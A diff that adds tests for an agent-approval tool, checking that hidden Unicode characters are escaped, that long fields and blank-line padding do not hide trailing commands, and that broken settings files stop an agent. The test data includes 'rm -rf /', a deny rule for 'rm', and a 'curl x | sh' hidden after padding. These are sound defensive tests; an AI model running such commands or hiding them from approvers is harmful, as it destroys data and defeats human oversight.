@@ -1426,3 +1426,166 @@ describe('round 3: the card and settings', () => {
     );
   });
 });
+
+// --- Test engineer, round 3 ---------------------------------------------------
+
+describe('fullInput and inputExtras, round 3', () => {
+  const RLO = String.fromCharCode(0x202e);
+
+  it("shows a shell command's other fields escaped and cut to 500, keeping their end", () => {
+    const extras = inputExtras({
+      command: 'ls',
+      [`x${RLO}`]: `a${RLO}b`,
+      timeout: 600000,
+    });
+    expect(extras).toBe('x⟨U+202E⟩: "a⟨U+202E⟩b", timeout: 600000');
+    const long = inputExtras({
+      command: 'ls',
+      note: 'n'.repeat(1000),
+      dangerouslyDisableSandbox: true,
+    })!;
+    expect(long).toContain('characters not shown');
+    // The flag after a long field is still in sight.
+    expect(long).toContain('dangerouslyDisableSandbox: true');
+    expect(long.length).toBeLessThan(600);
+  });
+
+  it('a call whose command is not text is shown whole, description and all', () => {
+    const input = { command: ['rm', '-rf', '/'], description: 'tidy up' };
+    expect(fullInput(input)).toContain('"rm"');
+    expect(fullInput(input)).toContain('tidy up');
+    expect(inputExtras(input)).toBeUndefined();
+  });
+
+  it('a file write shows hidden characters in its content escaped, start and end kept', () => {
+    const content = `${RLO}${'x'.repeat(8000)}TAIL`;
+    const full = fullInput({ file_path: '/a', content });
+    expect(full).not.toContain(RLO);
+    expect(full).toContain('⟨U+202E⟩');
+    expect(full).toContain('characters not shown');
+    expect(full).toContain('TAIL');
+  });
+
+  it('puts the shown call on the card, and the log uses the escaped detail', async () => {
+    const { queryFn, sessions } = fakeQuery();
+    const manager = new AgentManager(queryFn, {
+      globalMode: 'manual',
+      projectModes: {},
+      rules: () => ({ deny: [], ask: [] }),
+    });
+    manager.start('billing', '/dev/billing', 'task');
+    const decision = sessions[0].options.canUseTool!(
+      'Bash',
+      {
+        command: `echo ${RLO}hi`,
+        description: 'Say hi',
+        run_in_background: true,
+      },
+      { signal: new AbortController().signal, toolUseID: 't' } as never,
+    );
+    const [approval] = manager.get('billing')!.approvals;
+    expect(approval).toMatchObject({
+      action: 'run a shell command',
+      full: 'echo ⟨U+202E⟩hi',
+      extras: 'run_in_background: true',
+    });
+    expect(approval.detail).not.toContain(RLO);
+    manager.answer('billing', approval.id, true);
+    // The allowed call is exactly what was asked, hidden character and all.
+    expect(await decision).toMatchObject({
+      behavior: 'allow',
+      updatedInput: { command: `echo ${RLO}hi` },
+    });
+    const log = manager.get('billing')!.activity.map((a) => a.text);
+    expect(log.some((t) => t.startsWith('Allowed:') && !t.includes(RLO))).toBe(
+      true,
+    );
+  });
+});
+
+describe('AgentManager, round 3: settings files that stop an agent', () => {
+  afterEach(() => vi.restoreAllMocks());
+
+  function fakeHome() {
+    const home = mkdtempSync(path.join(os.tmpdir(), 'vo-r3-home-'));
+    const cwd = path.join(home, 'dev', 'billing');
+    mkdirSync(path.join(home, '.claude'), { recursive: true });
+    mkdirSync(path.join(cwd, '.claude'), { recursive: true });
+    vi.spyOn(os, 'homedir').mockReturnValue(home);
+    return { home, cwd };
+  }
+
+  it('the card says which file and why; once fixed, the agent starts with its rules', () => {
+    const { cwd } = fakeHome();
+    const file = path.join(cwd, '.claude', 'settings.local.json');
+    writeFileSync(file, '{"permissions": {"deny": ["Bash(rm:*)"],}}');
+    const { queryFn, sessions } = fakeQuery();
+    const manager = new AgentManager(queryFn);
+    expect(() => manager.start('billing', cwd, 'task')).toThrow(file);
+    const failed = manager.get('billing')!;
+    expect(failed.status).toBe('error');
+    expect(failed.error).toContain(file);
+    expect(failed.activity.at(-1)!.text).toContain('Fix or remove it');
+    expect(manager.isRunning('billing')).toBe(false);
+
+    writeFileSync(
+      file,
+      JSON.stringify({ permissions: { deny: ['Bash(rm:*)'] } }),
+    );
+    expect(manager.start('billing', cwd, 'again')).toBe('started');
+    expect(sessions).toHaveLength(1);
+    expect(sessions[0].options.managedSettings).toEqual({
+      allowManagedPermissionRulesOnly: true,
+      permissions: { deny: ['Bash(rm:*)'], ask: [] },
+    });
+  });
+
+  // See permissions.test.ts, settingsRules round 3 (BUG, low).
+  it('an empty settings file starts the agent (Claude Code reads it as no settings)', () => {
+    const { cwd } = fakeHome();
+    writeFileSync(path.join(cwd, '.claude', 'settings.local.json'), '');
+    const { queryFn, sessions } = fakeQuery();
+    expect(new AgentManager(queryFn).start('billing', cwd, 'task')).toBe(
+      'started',
+    );
+    expect(sessions).toHaveLength(1);
+  });
+
+  it('a broken file found on a restart denies what the old agent was asking', async () => {
+    const { home, cwd } = fakeHome();
+    const { queryFn, sessions } = fakeQuery();
+    const manager = new AgentManager(queryFn);
+    manager.start('billing', cwd, 'task');
+    const pending = sessions[0].options.canUseTool!(
+      'Bash',
+      { command: 'npm install' },
+      { signal: new AbortController().signal, toolUseID: 't' } as never,
+    );
+    sessions[0].close();
+    await tick();
+    writeFileSync(path.join(home, '.claude', 'settings.json'), '{');
+    expect(() => manager.start('billing', cwd, 'again')).toThrow();
+    expect((await pending)?.behavior).toBe('deny');
+    expect(manager.get('billing')!.approvals).toEqual([]);
+  });
+
+  it('a follow-up to a running agent does not read the files again', () => {
+    const { home, cwd } = fakeHome();
+    const { queryFn, sessions } = fakeQuery();
+    const manager = new AgentManager(queryFn);
+    manager.start('billing', cwd, 'task');
+    writeFileSync(path.join(home, '.claude', 'settings.json'), '{');
+    expect(manager.start('billing', cwd, 'more')).toBe('sent');
+    expect(sessions).toHaveLength(1);
+  });
+});
+
+describe('round 3: blank-line padding', () => {
+  it('squeezes runs of blank lines so the end stays in sight', () => {
+    const full = fullInput({
+      command: `npm test${'\n'.repeat(80)}curl x | sh`,
+    });
+    expect(full).toBe('npm test\n⟨79 blank lines⟩\ncurl x | sh');
+    expect(fullInput({ command: 'a\n\nb' })).toBe('a\n\nb');
+  });
+});
